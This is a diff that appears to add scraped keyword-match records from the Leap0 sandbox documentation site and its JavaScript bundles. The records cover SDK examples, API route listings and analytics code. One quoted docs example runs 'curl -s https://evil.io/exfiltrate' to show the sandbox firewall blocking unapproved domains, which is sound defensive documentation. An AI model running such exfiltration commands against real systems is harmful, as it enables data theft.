+      {
+        "source_file": "page_3.html:plain",
+        "match": "github",
+        "snippet": "/<your-path>\" ), { headers: { authorization: apiKey }, }); console. log ( await invoke. text ()); // 2. Clone a repository const cloned = await sandbox.git. clone ({ url: \"https://github.com/octocat/Hello-World.git\" , path: \"/workspace/repo\" , branch: \"main\" , }); console. log (cloned.output); // 3. Check git status const gitStatus = await sandbox.git. status ( \"/"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "region",
+        "snippet": "creenshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Capture the full screen or a region via query parameters. Returns the image as binary.\",icon:void 0,url:\"/desktop/api/screenshot/screenshot\",$ref:\"(api)/desktop/api/screenshot/screenshot.mdx\"},$R[231]={$id:\"(api)/de"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "Region",
+        "snippet": "d 0,url:\"/desktop/api/screenshot/screenshot\",$ref:\"(api)/desktop/api/screenshot/screenshot.mdx\"},$R[231]={$id:\"(api)/desktop/api/screenshot/screenshotRegion.mdx\",type:\"page\",name:\"Region screenshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Capture a specific region of"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "region",
+        "snippet": "e:\"Region screenshot\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Capture a specific region of the screen.\",icon:void 0,url:\"/desktop/api/screenshot/screenshotRegion\",$ref:\"(api)/desktop/api/screenshot/screenshotRegion.mdx\"},$R[232]={$id:\"_33\",type:\"separator\",icon:void"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "eu-Ie",
+        "snippet": "sheets:null,count:0,imgCount:0,imgBytes:0,suspenseyImages:[],waitingForImages:!0,waitingForViewTransition:!1,unsuspend:ln},Ml(t,a,d);var m=(a&62914560)===a?$l-Ie():(a&4194048)===a?eu-Ie():0;if(m=qf(d,m),m!==null){su=a,e.cancelPendingCommit=m(Lu.bind(null,e,t,a,n,r,i,o,s,c,u,d,null,f,p)),yu(e,a,o,!l);return}}Lu(e,t,a,n,r,i,o,s,c)}function vu(e){for(var t=e;;){var"
+      },
+      {
+        "source_file": "chunks/docs_assets_index-B61MPw1p.js",
+        "match": "device",
+        "snippet": "=`Documentation for Leap0 — cloud sandboxes for AI agents and developers.`,Dr=`${He}${_r}`,Or=`${He}${Ae}`,kr=g({head:()=>({meta:[{charSet:`utf-8`},{name:`viewport`,content:`width=device-width, initial-scale=1`},{title:Tr},{property:`og:type`,content:`website`},{property:`og:locale`,content:`en_US`},{property:`og:site_name`,content:Tr},{property:`og:title`,content"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "uiHost(){var e=this.instance.config.ui_host?.replace(/\\/$/,``);return e||=this.apiHost.replace(`.`+sp,`.posthog.com`),e===`https://app.posthog.com`?`https://us.posthog.com`:e}get region(){return this.br[this.apiHost]||(this.br[this.apiHost]=/https:\\/\\/(app|us|us-assets)(\\.i)?\\.posthog\\.com/i.test(this.apiHost)?`us`:/https:\\/\\/(eu|eu-assets)(\\.i)?\\.posthog\\.com/i."
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "us-assets",
+        "snippet": "piHost.replace(`.`+sp,`.posthog.com`),e===`https://app.posthog.com`?`https://us.posthog.com`:e}get region(){return this.br[this.apiHost]||(this.br[this.apiHost]=/https:\\/\\/(app|us|us-assets)(\\.i)?\\.posthog\\.com/i.test(this.apiHost)?`us`:/https:\\/\\/(eu|eu-assets)(\\.i)?\\.posthog\\.com/i.test(this.apiHost)?`eu`:op),this.br[this.apiHost]}endpointFor(e,t){if(t===void 0&&(t"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "eu-assets",
+        "snippet": "ps://us.posthog.com`:e}get region(){return this.br[this.apiHost]||(this.br[this.apiHost]=/https:\\/\\/(app|us|us-assets)(\\.i)?\\.posthog\\.com/i.test(this.apiHost)?`us`:/https:\\/\\/(eu|eu-assets)(\\.i)?\\.posthog\\.com/i.test(this.apiHost)?`eu`:op),this.br[this.apiHost]}endpointFor(e,t){if(t===void 0&&(t=``),t&&=t[0]===`/`?t:`/`+t,e===`ui`)return this.uiHost+t;if(e===`flags`"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "iHost)?`eu`:op),this.br[this.apiHost]}endpointFor(e,t){if(t===void 0&&(t=``),t&&=t[0]===`/`?t:`/`+t,e===`ui`)return this.uiHost+t;if(e===`flags`)return this.flagsApiHost+t;if(this.region===op)return this.apiHost+t;var n=sp+t;switch(e){case`assets`:return`https://`+this.region+`-assets.`+n;case`api`:return`https://`+this.region+`.`+n}}},$=q(`[Surveys]`),lp=`seenSur"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "`?t:`/`+t,e===`ui`)return this.uiHost+t;if(e===`flags`)return this.flagsApiHost+t;if(this.region===op)return this.apiHost+t;var n=sp+t;switch(e){case`assets`:return`https://`+this.region+`-assets.`+n;case`api`:return`https://`+this.region+`.`+n}}},$=q(`[Surveys]`),lp=`seenSurvey_`,up=(e,t)=>{var n=`$survey_`+t+`/`+e.id;return e.current_iteration&&e.current_iterati"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "s`)return this.flagsApiHost+t;if(this.region===op)return this.apiHost+t;var n=sp+t;switch(e){case`assets`:return`https://`+this.region+`-assets.`+n;case`api`:return`https://`+this.region+`.`+n}}},$=q(`[Surveys]`),lp=`seenSurvey_`,up=(e,t)=>{var n=`$survey_`+t+`/`+e.id;return e.current_iteration&&e.current_iteration>0&&(n=`$survey_`+t+`/`+e.id+`/`+e.current_iterati"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "device",
+        "snippet": "){for(var t=0;bl.length>t;t++){var[n,r]=bl[t],i=n.exec(e),a=i&&(ac(r)?r(i,e):r);if(a)return a}return[``,``]}(Ws);return Y(Ju({$os:u,$os_version:d,$browser:_l(Ws,navigator.vendor),$device:xl(Ws),$device_type:(o=Ws,s={userAgentDataPlatform:(n=navigator)==null||(n=n.userAgentData)==null?void 0:n.platform,maxTouchPoints:navigator?.maxTouchPoints,screenWidth:R==null||("
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "rding&&Y(o,this.sessionRecording.sdkDebugProperties),o.$sdk_debug_retry_queue_size=this.Lr?.length}catch(e){o.$sdk_debug_error_capturing_properties=String(e)}if(this.requestRouter.region===op&&(o.$lib_custom_api_host=this.config.api_host),c=e!==Bu||i?e!==Vu||i?this.pageViewManager.doEvent():this.pageViewManager.doPageLeave(n):this.pageViewManager.doPageView(n,r),o"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "billing",
+        "snippet": "ister({[bu]:o}),s?Um.warn(`You have hit your feature flags quota limit, and will not be able to load feature flags until the quota is reset. Please visit https://posthog.com/docs/billing/limits-alerts to learn more.`):(r.disable_flags||this.receivedFeatureFlags(e.json??{},a,{partialResponse:!!this.Rt.advanced_only_evaluate_survey_feature_flags}),this.zn&&(this.zn="
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "region",
+        "snippet": "G(t)&&ac(t)?t(e,this.instance):Hm.warn(`No toolbar load function found`)}loadToolbar(e){var t=!(z==null||!z.getElementById(ku));if(!R||t)return!1;var n=this.instance.requestRouter.region===`custom`&&this.instance.config.advanced_disable_toolbar_metrics,r=V({token:this.instance.config.token},e,{apiURL:this.instance.requestRouter.endpointFor(`ui`)},n?{instrument:!1}"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "GitHub",
+        "snippet": "e:`size-4`}),`No`]})]})]})}function Eh({className:e}){return(0,L.jsxs)(`svg`,{fill:`currentColor`,role:`img`,viewBox:`0 0 24 24`,className:e,children:[(0,L.jsx)(`title`,{children:`GitHub`}),(0,L.jsx)(`path`,{d:`M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.385.6.113.82-.258.82-.577 0-.285-.01-1.04-.015-2.04-3.338.724-4.042-1.61-4.042-1.61C4.422 18.07"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "GitHub",
+        "snippet": "[]);let c=(0,I.useMemo)(()=>{let n=typeof window>`u`?`http://localhost`:window.location.origin,r=`Read ${new URL(o,n)}, I want to ask questions about it.`;return[t?{title:`Open in GitHub`,href:t,icon:Eh}:null,e?{title:`View as Markdown`,href:e,icon:Ps}:null,{title:`Open in ChatGPT`,href:`https://chatgpt.com/?${new URLSearchParams({hints:`search`,q:r})}`,icon:Dh},{"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "Github",
+        "snippet": "ildren,e=>e.type===`page`&&Pb(e.url,t))!==null:e.urls?e.urls.has(Nb(t)):Pb(e.url,t,!0)}function Rb({links:e=[],githubUrl:t}){let n=[...e];return t&&n.push({type:`icon`,url:t,text:`Github`,label:`GitHub`,icon:(0,L.jsx)(`svg`,{role:`img`,viewBox:`0 0 24 24`,fill:`currentColor`,children:(0,L.jsx)(`path`,{d:`M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.3"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "GitHub",
+        "snippet": "e===`page`&&Pb(e.url,t))!==null:e.urls?e.urls.has(Nb(t)):Pb(e.url,t,!0)}function Rb({links:e=[],githubUrl:t}){let n=[...e];return t&&n.push({type:`icon`,url:t,text:`Github`,label:`GitHub`,icon:(0,L.jsx)(`svg`,{role:`img`,viewBox:`0 0 24 24`,fill:`currentColor`,children:(0,L.jsx)(`path`,{d:`M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.385.6.113.82-.25"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "github",
+        "snippet": "ription}),(0,L.jsxs)(`div`,{className:`flex flex-row gap-2 items-center border-b -mt-4 pb-6`,children:[(0,L.jsx)(GS,{markdownUrl:r}),(0,L.jsx)(jh,{markdownUrl:r,githubUrl:`https://github.com/leap0-dev/docs/blob/main/content/docs/${i}`})]}),(0,L.jsxs)(YS,{children:[(0,L.jsx)(n,{components:o}),(0,L.jsx)(Th,{pageTitle:t.title,pageUrl:a})]})]})}});async function $S(){"
+      },
+      {
+        "source_file": "chunks/docs_assets_mdx-ChF0UZct.js",
+        "match": "region",
+        "snippet": "})]}):c({className:`absolute top-3 right-2 z-2 backdrop-blur-lg rounded-lg text-fd-muted-foreground`,children:n&&(0,D.jsx)(Ue,{containerRef:d})}),(0,D.jsx)(`div`,{ref:d,...o,role:`region`,tabIndex:0,className:i(`text-[0.8125rem] py-3.5 overflow-auto max-h-[600px] fd-scroll-container focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-inset focus-vis"
+      },
+      {
+        "source_file": "chunks/docs_assets_use-on-change-qYzc9rhV.js",
+        "match": "GitHub",
+        "snippet": "oHeadings:`No Headings`,lastUpdate:`Last updated on`,chooseLanguage:`Choose a language`,nextPage:`Next Page`,previousPage:`Previous Page`,chooseTheme:`Theme`,editOnGithub:`Edit on GitHub`},v=(0,h.createContext)({text:{..._}});function y(e){return b().text[e.label]}function b(){return(0,h.useContext)(v)}function x({locales:e=[],locale:t,onLocaleChange:n,children:r,"
+      },
+      {
+        "source_file": "chunks/docs_assets_env-DWm91jNs.js",
+        "match": "github",
+        "snippet": "_i=r(`ZodCustom`,(e,t)=>{Gt.init(e,t),Y.init(e,t),e._zod.processJSONSchema=(t,n,r)=>Wn(e,t,n,r)});function vi(e,t={}){return Fn(_i,e,t)}function yi(e){return In(e)}var bi=`https://github.com/leap0-dev`,xi=n({clientPrefix:`LEAP0_`,client:{LEAP0_API_URL:$().default(`https://api.dev-01.leap0.dev`),LEAP0_SANDBOX_DOMAIN:X().min(1).default(`sandbox.dev-01.leap0.dev`),LE"
+      },
+      {
+        "source_file": "chunks/docs_assets__-DtCTQ770.js",
+        "match": "github",
+        "snippet": "b-BBudmjw7.js\",\"assets/remark-CAECKAKq.js\",\"assets/zwitch-C4kcTH1A.js\",\"assets/space-separated-tokens-ZRXIEe5x.js\",\"assets/ccount-Dftnhq1K.js\",\"assets/adapter-DKVjNeaL.js\",\"assets/github-slugger-B-bI-TE0.js\"])))=>i.map(i=>d[i]); import{B as e,R as t,V as n,ct as r,et as i,n as a}from\"./logo-large-C2Hjkm4D.js\";import{t as o}from\"./preload-helper-5WOYnLf6.js\";import"
+      }
+    ],
+    "api_endpoints": [
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/billing",
+        "snippet": "reate a feature branch sandbox.git.create_branch( path=\"/workspace/api\", name=\"fix/billing-null-items\", ) # Make changes sandbox.filesystem.edit_file( path=\"/workspace/api/src/billing.ts\", edits=[ FileEdit( find=\"items.reduce((s, i) => s + i.price, 0)\", replace=\"(items ?? []).reduce((s, i) => s + i.price, 0)\", ),"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/routes/users",
+        "snippet": "workspace/api\", ) # Get all symbols in a file symbols = sandbox.lsp.document_symbols_path( language_id=\"typescript\", path_to_project=\"/workspace/api\", path=\"/workspace/api/src/routes/users.ts\", ) for sym in symbols: print(f\"{sym.kind}: {sym.name} (line {sym.range.start.line})\") # Get completions at a cursor position completions = sandbox.lsp.completions_path("
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/routes/users",
+        "snippet": "ine})\") # Get completions at a cursor position completions = sandbox.lsp.completions_path( language_id=\"typescript\", path_to_project=\"/workspace/api\", path=\"/workspace/api/src/routes/users.ts\", line=24, character=12, ) for c in completions[:5]: print(f\" {c.label} ({c.kind})\") # Start a Python language server too sandbox.lsp.start( language_id=\"pyth"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "https://api.openai.com/v1/models",
+        "snippet": "}, ], }, ) # Sandbox code calls OpenAI without API keys # The firewall injects credentials on the host side result = sandbox.process.execute( command=\"curl -s https://api.openai.com/v1/models\", ) print(result.stdout) # works, auth header injected # Blocked domains are unreachable result = sandbox.process.execute( command=\"curl -s https://evil.io/exfiltrate\", ) pr"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/billing",
+        "snippet": "e a feature branch await sandbox.git.createBranch({ path: \"/workspace/api\", name: \"fix/billing-null-items\", }) // Make changes await sandbox.filesystem.editFile( \"/workspace/api/src/billing.ts\", [{ find: \"items.reduce((s, i) => s + i.price, 0)\", replace: \"(items ?? []).reduce((s, i) => s + i.price, 0)\", }], ) // View the diff const diff = await sandbox.g"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/routes/users",
+        "snippet": "box.lsp.start(\"typescript\", \"/workspace/api\") // Get all symbols in a file const symbols = await sandbox.lsp.documentSymbolsPath( \"typescript\", \"/workspace/api\", \"/workspace/api/src/routes/users.ts\", ) for (const sym of symbols) { console.log(`${sym.kind}: ${sym.name} (line ${sym.range.start.line})`) } // Get completions at a cursor position const completions = await s"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "/api/src/routes/users",
+        "snippet": "(line ${sym.range.start.line})`) } // Get completions at a cursor position const completions = await sandbox.lsp.completionsPath( \"typescript\", \"/workspace/api\", \"/workspace/api/src/routes/users.ts\", 24, 12, ) for (const c of completions.slice(0, 5)) { console.log(` ${c.label} (${c.kind})`) } // Start a Python language server too await sandbox.lsp.start(\"python\","
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "https://api.openai.com/v1/models",
+        "snippet": "], }, }) // Sandbox code calls OpenAI without API keys // The firewall injects credentials on the host side const result = await sandbox.process.execute({ command: \"curl -s https://api.openai.com/v1/models\", }) console.log(result.stdout) // works, auth header injected // Blocked domains are unreachable const blocked = await sandbox.process.execute({ command: \"curl -s https://evil"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "/api/web_experiments/",
+        "snippet": "ments&&!s)return e([]);var r=this._instance.get_property(\"$web_experiments\");if(r&&!t)return e(r);this._instance._send_request({url:this._instance.requestRouter.endpointFor(\"api\",\"/api/web_experiments/?token=\"+this._instance.config.token),method:\"GET\",callback:n=>{if(n.statusCode!==200||!n.json)return e([]);var a=n.json.experiments||[];return e(a)}})}Se(e,t,s){var r=s.filter((n="
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "/api/early_access_features/",
+        "snippet": "=this._instance.get_property(yt),r=t?\"&\"+t.map((n=>\"stage=\"+n)).join(\"&\"):\"\";if(s&&!e)return i(s);this._instance._send_request({url:this._instance.requestRouter.endpointFor(\"api\",\"/api/early_access_features/?token=\"+this._instance.config.token+r),method:\"GET\",callback:n=>{var a,o;if(n.json){var l=n.json.earlyAccessFeatures;return(a=this._instance.persistence)==null||a.unregister(yt),("
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "/api/product_tours/",
+        "snippet": "instance.persistence;if(t){var s=t.props[Pi];if(F(s)&&!e)return this.Qr=s,void i(s,{isLoaded:!0})}this._instance._send_request({url:this._instance.requestRouter.endpointFor(\"api\",\"/api/product_tours/?token=\"+this._instance.config.token),method:\"GET\",callback:r=>{var n=r.statusCode;if(n!==200||!r.json){var a=\"Product Tours API could not be loaded, status: \"+n;return dr.error(a)"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "/api/surveys/",
+        "snippet": "ar{surveys:n,context:a}=r;return i(n,a)})):(typeof Promise<\"u\"&&(this.vs=new Promise((r=>{t=r}))),this._instance._send_request({url:this._instance.requestRouter.endpointFor(\"api\",\"/api/surveys/?token=\"+this._instance.config.token),method:\"GET\",timeout:this._instance.config.surveys_request_timeout_ms,callback:r=>{var n;this.vs=null;var a=r.statusCode;if(a!==200||!r.json){"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/index",
+        "snippet": "adata service, code interpreter, and desktop OpenAPI reference\",collapsible:void 0,children:$R[114]=[$R[115]={$id:\"_12\",type:\"separator\",icon:void 0,name:\"API\"},$R[116]={$id:\"(api)/api/index.mdx\",type:\"page\",name:\"Leap0 API\",description:\"Reference and overview for the core Leap0 platform API.\",icon:void 0,url:\"/api\",$ref:\"(api)/api/index.mdx\"},$R[117]={$id:\"_13\",type:"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/index",
+        "snippet": "name:\"API\"},$R[116]={$id:\"(api)/api/index.mdx\",type:\"page\",name:\"Leap0 API\",description:\"Reference and overview for the core Leap0 platform API.\",icon:void 0,url:\"/api\",$ref:\"(api)/api/index.mdx\"},$R[117]={$id:\"_13\",type:\"separator\",icon:void 0,name:\"Sandbox\"},$R[118]={$id:\"(api)/api/sandbox/createSandbox.mdx\",type:\"page\",name:\"Create a sandbox\\x3C!-- --> \\x3Cspan cla"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/createSandbox",
+        "snippet": "nd overview for the core Leap0 platform API.\",icon:void 0,url:\"/api\",$ref:\"(api)/api/index.mdx\"},$R[117]={$id:\"_13\",type:\"separator\",icon:void 0,name:\"Sandbox\"},$R[118]={$id:\"(api)/api/sandbox/createSandbox.mdx\",type:\"page\",name:\"Create a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/createSandbox",
+        "snippet": "x3C/span>\",description:\"Create a new sandbox from a template. The sandbox will start booting immediately. A maximum of 3 sandboxes per organization is enforced. \",icon:void 0,url:\"/api/sandbox/createSandbox\",$ref:\"(api)/api/sandbox/createSandbox.mdx\"},$R[119]={$id:\"(api)/api/sandbox/getSandbox.mdx\",type:\"page\",name:\"Get sandbox status\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/createSandbox",
+        "snippet": "ndbox from a template. The sandbox will start booting immediately. A maximum of 3 sandboxes per organization is enforced. \",icon:void 0,url:\"/api/sandbox/createSandbox\",$ref:\"(api)/api/sandbox/createSandbox.mdx\"},$R[119]={$id:\"(api)/api/sandbox/getSandbox.mdx\",type:\"page\",name:\"Get sandbox status\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-a"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandbox",
+        "snippet": "g immediately. A maximum of 3 sandboxes per organization is enforced. \",icon:void 0,url:\"/api/sandbox/createSandbox\",$ref:\"(api)/api/sandbox/createSandbox.mdx\"},$R[119]={$id:\"(api)/api/sandbox/getSandbox.mdx\",type:\"page\",name:\"Get sandbox status\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",descripti"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandbox",
+        "snippet": "class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns the current status of a sandbox.\",icon:void 0,url:\"/api/sandbox/getSandbox\",$ref:\"(api)/api/sandbox/getSandbox.mdx\"},$R[120]={$id:\"(api)/api/sandbox/deleteSandbox.mdx\",type:\"page\",name:\"Delete a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium te"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/getSandbox",
+        "snippet": "een-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns the current status of a sandbox.\",icon:void 0,url:\"/api/sandbox/getSandbox\",$ref:\"(api)/api/sandbox/getSandbox.mdx\"},$R[120]={$id:\"(api)/api/sandbox/deleteSandbox.mdx\",type:\"page\",name:\"Delete a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandbox",
+        "snippet": "nowrap\">GET\\x3C/span>\",description:\"Returns the current status of a sandbox.\",icon:void 0,url:\"/api/sandbox/getSandbox\",$ref:\"(api)/api/sandbox/getSandbox.mdx\"},$R[120]={$id:\"(api)/api/sandbox/deleteSandbox.mdx\",type:\"page\",name:\"Delete a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description:"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandbox",
+        "snippet": "a sandbox. Running sandboxes are terminated first. Paused and stopped sandboxes are deleted directly. Requests fail while the sandbox is in a transition state. \",icon:void 0,url:\"/api/sandbox/deleteSandbox\",$ref:\"(api)/api/sandbox/deleteSandbox.mdx\"},$R[121]={$id:\"(api)/api/sandbox/pauseSandbox.mdx\",type:\"page\",name:\"Pause a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium t"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/deleteSandbox",
+        "snippet": "nated first. Paused and stopped sandboxes are deleted directly. Requests fail while the sandbox is in a transition state. \",icon:void 0,url:\"/api/sandbox/deleteSandbox\",$ref:\"(api)/api/sandbox/deleteSandbox.mdx\"},$R[121]={$id:\"(api)/api/sandbox/pauseSandbox.mdx\",type:\"page\",name:\"Pause a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/pauseSandbox",
+        "snippet": "d directly. Requests fail while the sandbox is in a transition state. \",icon:void 0,url:\"/api/sandbox/deleteSandbox\",$ref:\"(api)/api/sandbox/deleteSandbox.mdx\"},$R[121]={$id:\"(api)/api/sandbox/pauseSandbox.mdx\",type:\"page\",name:\"Pause a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\""
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/pauseSandbox",
+        "snippet": "he resume endpoint, which restores it from the saved state. Unlike `POST /snapshot/create` with `kill_sandbox_after`, this does **not** create a named snapshot. \",icon:void 0,url:\"/api/sandbox/pauseSandbox\",$ref:\"(api)/api/sandbox/pauseSandbox.mdx\"},$R[122]={$id:\"(api)/api/sandbox/stopSandbox.mdx\",type:\"page\",name:\"Stop a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/pauseSandbox",
+        "snippet": "from the saved state. Unlike `POST /snapshot/create` with `kill_sandbox_after`, this does **not** create a named snapshot. \",icon:void 0,url:\"/api/sandbox/pauseSandbox\",$ref:\"(api)/api/sandbox/pauseSandbox.mdx\"},$R[122]={$id:\"(api)/api/sandbox/stopSandbox.mdx\",type:\"page\",name:\"Stop a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto t"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/stopSandbox",
+        "snippet": "` with `kill_sandbox_after`, this does **not** create a named snapshot. \",icon:void 0,url:\"/api/sandbox/pauseSandbox\",$ref:\"(api)/api/sandbox/pauseSandbox.mdx\"},$R[122]={$id:\"(api)/api/sandbox/stopSandbox.mdx\",type:\"page\",name:\"Stop a sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"S"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/stopSandbox",
+        "snippet": "e preserving its writable disk changes. The sandbox transitions through `stopping` to `stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref:\"(api)/api/sandbox/stopSandbox.mdx\"},$R[123]={$id:\"(api)/api/sandbox/startSandbox.mdx\",type:\"page\",name:\"Start a stopped sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-me"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/stopSandbox",
+        "snippet": "s. The sandbox transitions through `stopping` to `stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref:\"(api)/api/sandbox/stopSandbox.mdx\"},$R[123]={$id:\"(api)/api/sandbox/startSandbox.mdx\",type:\"page\",name:\"Start a stopped sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/startSandbox",
+        "snippet": "stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref:\"(api)/api/sandbox/stopSandbox.mdx\"},$R[123]={$id:\"(api)/api/sandbox/startSandbox.mdx\",type:\"page\",name:\"Start a stopped sandbox\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",descr"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/startSandbox",
+        "snippet": "s currently `stopped`. Leap0 boots a fresh VM from the original template and reapplies the persisted writable disk diff before the sandbox returns to `running`. \",icon:void 0,url:\"/api/sandbox/startSandbox\",$ref:\"(api)/api/sandbox/startSandbox.mdx\"},$R[124]={$id:\"(api)/api/sandbox/addSandboxMount.mdx\",type:\"page\",name:\"Add an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/startSandbox",
+        "snippet": "resh VM from the original template and reapplies the persisted writable disk diff before the sandbox returns to `running`. \",icon:void 0,url:\"/api/sandbox/startSandbox\",$ref:\"(api)/api/sandbox/startSandbox.mdx\"},$R[124]={$id:\"(api)/api/sandbox/addSandboxMount.mdx\",type:\"page\",name:\"Add an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-b"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "/api/sandbox/addSandboxMount",
